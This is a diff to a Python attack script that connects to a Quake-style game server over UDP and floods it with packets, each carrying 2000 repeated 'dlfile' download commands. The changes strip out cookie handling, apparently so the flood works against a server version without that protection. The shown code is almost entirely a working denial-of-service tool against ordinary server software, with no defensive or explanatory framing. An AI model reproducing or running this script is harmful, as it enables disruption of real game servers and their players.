@@ -63,7 +63,7 @@ def parse_protinfo(data):
 def connect(ip, port, challenge, timeout=3.0):
     s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
     s.settimeout(timeout)
-    protinfo = "\\ext\\1\\qport\\12345"
+    protinfo = "\\ext\\0\\qport\\12345"
     userinfo = "\\name\\test\\model\\gordon\\topcolor\\1\\bottomcolor\\1"
     pkt = b"\xff\xff\xff\xffconnect 49 " + str(challenge).encode() + b" \"" + protinfo.encode() + b"\" \"" + userinfo.encode() + b"\"\n"
     try:
@@ -75,10 +75,8 @@ def connect(ip, port, challenge, timeout=3.0):
         s.close()
     return parse_protinfo(d)
 
-def build_attack_packet(sequence, qport, cookie, dlfile_cmds, use_cookie=True):
+def build_attack_packet(sequence, qport, dlfile_cmds):
     parts = []
-    if use_cookie:
-        parts.append(struct.pack("<Q", cookie))
     parts.append(struct.pack("<I", sequence))
     parts.append(struct.pack("<I", 0))
     parts.append(struct.pack("<H", qport))
@@ -101,9 +99,7 @@ def dlfile_attack(ip, port, duration):
         print(f"[-] connect failed")
         return
 
-    cookie = int(protinfo.get("cookie", "0"), 16) if "cookie" in protinfo else 0
-    use_cookie = cookie != 0
-    print(f"[+] connected, cookie: {cookie}, use_cookie: {use_cookie}")
+    print(f"[+] connected")
 
     resource = "models/player.mdl"
     attack_cmds = [f"dlfile {resource}"] * 2000
@@ -119,7 +115,7 @@ def dlfile_attack(ip, port, duration):
     def sender():
         nonlocal sequence, sent
         while not stop.is_set():
-            pkt = build_attack_packet(sequence, qport, cookie, attack_cmds, use_cookie)
+            pkt = build_attack_packet(sequence, qport, attack_cmds)
             try:
                 s.sendto(pkt, (ip, port))
                 sent += 1
